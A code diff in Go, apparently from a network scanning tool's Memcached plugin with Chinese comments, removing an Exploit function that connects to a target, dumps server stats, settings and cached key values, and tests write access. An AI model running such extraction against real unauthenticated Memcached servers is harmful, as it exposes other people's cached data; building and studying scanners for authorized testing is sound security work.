@@ -58,68 +58,6 @@ func (p *MemcachedPlugin) Scan(ctx context.Context, info *common.HostInfo) *Scan
 	}
 }
 
-// Exploit 执行Memcached利用操作 - 实现缓存数据提取功能
-func (p *MemcachedPlugin) Exploit(ctx context.Context, info *common.HostInfo, creds Credential) *ExploitResult {
-	// 建立Memcached连接
-	conn := p.connectToMemcached(ctx, info)
-	if conn == nil {
-		return &ExploitResult{
-			Success: false,
-			Error:   fmt.Errorf("Memcached连接失败"),
-		}
-	}
-	defer conn.Close()
-
-	target := fmt.Sprintf("%s:%s", info.Host, info.Ports)
-	common.LogSuccess(fmt.Sprintf("Memcached利用开始: %s", target))
-
-	var output strings.Builder
-	output.WriteString(fmt.Sprintf("=== Memcached利用结果 - %s ===\n", target))
-
-	// 获取服务器统计信息
-	if stats := p.getStats(conn); stats != "" {
-		output.WriteString(fmt.Sprintf("\n[服务器统计]\n%s\n", stats))
-	}
-
-	// 获取版本信息
-	if version := p.getVersion(conn); version != "" {
-		output.WriteString(fmt.Sprintf("\n[版本信息]\n%s\n", version))
-	}
-
-	// 获取所有键
-	if keys := p.getAllKeys(conn); len(keys) > 0 {
-		output.WriteString(fmt.Sprintf("\n[缓存键] (共%d个)\n", len(keys)))
-		for i, key := range keys {
-			if i >= 20 { // 限制显示前20个键
-				output.WriteString("... (更多键值)\n")
-				break
-			}
-			// 获取键的值
-			value := p.getValue(conn, key)
-			if len(value) > 100 {
-				value = value[:100] + "..."
-			}
-			output.WriteString(fmt.Sprintf("  %s: %s\n", key, value))
-		}
-	}
-
-	// 获取设置信息
-	if settings := p.getSettings(conn); settings != "" {
-		output.WriteString(fmt.Sprintf("\n[配置设置]\n%s\n", settings))
-	}
-
-	// 测试写权限
-	if writeTest := p.testWritePermission(conn); writeTest != "" {
-		output.WriteString(fmt.Sprintf("\n[写权限测试]\n%s\n", writeTest))
-	}
-
-	common.LogSuccess(fmt.Sprintf("Memcached利用完成: %s", target))
-
-	return &ExploitResult{
-		Success: true,
-		Output:  output.String(),
-	}
-}
 
 // testUnauthorizedAccess 测试未授权访问
 func (p *MemcachedPlugin) testUnauthorizedAccess(ctx context.Context, info *common.HostInfo) *ScanResult {
